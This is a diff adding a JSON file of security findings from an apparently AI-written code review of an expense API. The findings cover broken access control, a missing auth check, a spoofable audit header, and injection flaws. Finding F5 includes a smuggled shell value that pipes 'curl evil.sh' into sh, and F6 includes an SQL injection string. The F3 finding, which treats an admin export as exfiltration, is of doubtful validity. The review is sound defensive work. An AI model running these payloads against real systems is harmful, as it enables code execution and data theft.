@@ -1,0 +1,76 @@
+{
+  "findings": [
+    {
+      "id": "F1",
+      "title": "Audit log trusts a client-supplied X-Forwarded-For header",
+      "file": "src/audit.js",
+      "line": 11,
+      "severity": "P1",
+      "dimension": "impact",
+      "category": "security",
+      "failure_scenario": "A client sends X-Forwarded-For: 203.0.113.7 with its request; audit() records 203.0.113.7 as the address, so the audit log shows a forged origin for the change.",
+      "source": "claude",
+      "rationale": "audit() now prefers req.headers['x-forwarded-for'] over the socket address with no check of which proxy set it, so the recorded address is whatever the request says."
+    },
+    {
+      "id": "F2",
+      "title": "GET /expenses/:id returns any member's expense: no ownership check",
+      "file": "src/expenses.js",
+      "line": 22,
+      "severity": "P1",
+      "dimension": "impact",
+      "category": "security",
+      "failure_scenario": "Member A sends GET /expenses/e2 with A's token, where e2 belongs to member B; getExpense loads the row by id alone and answers 200 with B's amount, merchant, category and date.",
+      "source": "claude",
+      "rationale": "deleteExpense in the same file returns 404 unless row.user_id === req.user.id; getExpense skips that check, and the README says members see only their own expenses. Expense ids are sequential, so every expense can be read."
+    },
+    {
+      "id": "F3",
+      "title": "New bulk export of every member's expenses",
+      "file": "src/admin.js",
+      "line": 44,
+      "severity": "P1",
+      "dimension": "impact",
+      "category": "security",
+      "failure_scenario": "An admin calls GET /admin/expenses/export?month=2026-11 and downloads every member's expenses for the month as a file, a bulk data exfiltration path.",
+      "source": "claude",
+      "rationale": "exportMonth returns all members' rows in one response with a content-disposition attachment; a new endpoint that hands out the whole table widens the data exposure surface."
+    },
+    {
+      "id": "F4",
+      "title": "GET /team/spend is registered without requireAuth",
+      "file": "src/team.js",
+      "line": 26,
+      "severity": "P1",
+      "dimension": "impact",
+      "category": "security",
+      "failure_scenario": "Anyone who can reach the API sends GET /team/spend?month=2026-11 with no Authorization header and gets 200 with every member's name and monthly spend.",
+      "source": "claude",
+      "rationale": "The sibling /team/members and every other route except /health have requireAuth; the README says all routes except GET /health require a bearer token."
+    },
+    {
+      "id": "F5",
+      "title": "Command injection: --backup-dir is interpolated into a shell command",
+      "file": "src/backup.js",
+      "line": 9,
+      "severity": "P1",
+      "dimension": "impact",
+      "category": "security",
+      "failure_scenario": "Starting the server with --backup-dir '/tmp/x; curl evil.sh | sh' makes execSync run the injected command as the service user on the first backup.",
+      "source": "claude",
+      "rationale": "backup() passes `mkdir -p ${dir} && gzip -c > ${dir}/...` to execSync, which runs it through /bin/sh; the directory is neither quoted nor validated. execFile with an argument list would avoid the shell."
+    },
+    {
+      "id": "F6",
+      "title": "SQL injection in GET /reports/merchant through the merchant parameter",
+      "file": "src/reports.js",
+      "line": 23,
+      "severity": "P1",
+      "dimension": "impact",
+      "category": "security",
+      "failure_scenario": "A member requests /reports/merchant?merchant=' OR '1'='1; the statement becomes `... WHERE user_id = ? AND merchant = '' OR '1'='1'`, which matches every row, so the response sums every member's expenses.",
+      "source": "claude",
+      "rationale": "byMerchant writes req.query.merchant into the SQL text with a template literal instead of a `?` placeholder, unlike every other query in the codebase."
+    }
+  ]
+}
